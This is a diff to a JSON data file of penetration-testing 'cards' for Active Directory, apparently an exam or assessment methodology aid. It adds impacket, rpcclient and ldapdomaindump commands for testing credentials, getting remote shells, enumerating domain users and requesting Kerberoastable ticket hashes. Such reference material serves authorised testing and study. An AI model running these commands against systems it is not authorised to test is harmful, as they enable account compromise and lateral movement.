@@ -21060,6 +21060,18 @@
     "explanation": "If TCP 22 is open: check SSH. Use the bare username and confirm whether the account needs a domain-qualified form."
    },
    {
+    "cmd": "impacket-wmiexec '<DOMAIN>'/'<USER>':'<PASS>'@$IP",
+    "explanation": "If nxc errors or hangs through the tunnel: the same SMB login check with impacket. A prompt means local admin on this host; rpc_s_access_denied means the login is valid without admin rights; STATUS_LOGON_FAILURE means the credential is rejected."
+   },
+   {
+    "cmd": "impacket-psexec '<DOMAIN>'/'<USER>':'<PASS>'@$IP",
+    "explanation": "If wmiexec is blocked (TCP 135 filtered): the same check over 445 only. A SYSTEM prompt means local admin; \"share is not writable\" on every share means a valid login without admin rights."
+   },
+   {
+    "cmd": "impacket-mssqlclient '<DOMAIN>'/'<USER>':'<PASS>'@$IP -windows-auth",
+    "explanation": "If TCP 1433 is open and nxc mssql is unclear: log in with the domain account. A SQL> prompt confirms the login; drop -windows-auth for a SQL login such as sa. Continue on the MSSQL card."
+   },
+   {
     "cmd": "",
     "step": true,
     "explanation": "This check applies to the selected DC or member server. Test credentials on its open services, record the exact result, then open the matching foothold or service card. If no credential works, use 6 Spray & Paths before considering service exploitation.",
@@ -21644,6 +21656,22 @@
     "env": "windows"
    },
    {
+    "cmd": "impacket-GetADUsers '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -all",
+    "explanation": "The impacket user list: every account with its last logon and password-set date. A recent logon on a service or admin account marks it as in use and worth targeting."
+   },
+   {
+    "cmd": "impacket-lookupsid '<DOMAIN>'/'<USER>':'<PASS>'@$DC_IP | grep SidTypeUser",
+    "explanation": "RID cycling over SMB: lists user accounts when the LDAP bind is refused but the SMB login works. Feed the names to users.txt for AS-REP roasting and spraying."
+   },
+   {
+    "cmd": "rpcclient -U '<DOMAIN>/<USER>%<PASS>' $DC_IP -c 'enumdomusers;querydispinfo'",
+    "explanation": "RPC route to the same list. querydispinfo prints each account's description field, where passwords are sometimes left."
+   },
+   {
+    "cmd": "ldapdomaindump -u '<DOMAIN>\\<USER>' -p '<PASS>' -o ldd $DC_IP",
+    "explanation": "Writes users, groups and computers as HTML and greppable files into ldd/. Open ldd/domain_users.html and read the description and flags columns."
+   },
+   {
     "cmd": "ldapsearch -x -H ldap://$DC_IP -D 'user@domain.local' -w 'password' -b 'DC=domain,DC=local' '(objectClass=user)' sAMAccountName description",
     "explanation": "Raw LDAP equivalent — use when you need a filter nxc does not expose"
    },
@@ -21857,7 +21885,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "SPN accounts or AS-REP hashes identified. Record the account, evidence and the exact result before following its dedicated card."
+    "when": "SPN accounts or AS-REP accounts identified. Record the account and the exact output, then request and crack the hash on the Kerberoasting card.",
+    "next": "v3-ad-3"
    },
    {
     "set": "done_none",
@@ -21874,9 +21903,13 @@
     "explanation": "Raw LDAP view of user-account SPNs — note the objectClass=user filter that excludes computers"
    },
    {
+    "cmd": "impacket-GetUserSPNs '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -outputfile kerberoast.txt",
+    "explanation": "An SPN account was listed: request its ticket hash now. The hashes land in kerberoast.txt, the file the Kerberoasting card cracks."
+   },
+   {
     "cmd": "",
     "step": true,
-    "explanation": "Roastable accounts found: request and crack on the 6 Spray & Paths cards, do not repeat it here",
+    "explanation": "Hash requested or AS-REP account found: crack it on the 6 Spray & Paths cards, then run the new credential through the new-credential loop",
     "links": [
      [
       "v3-ad-3",
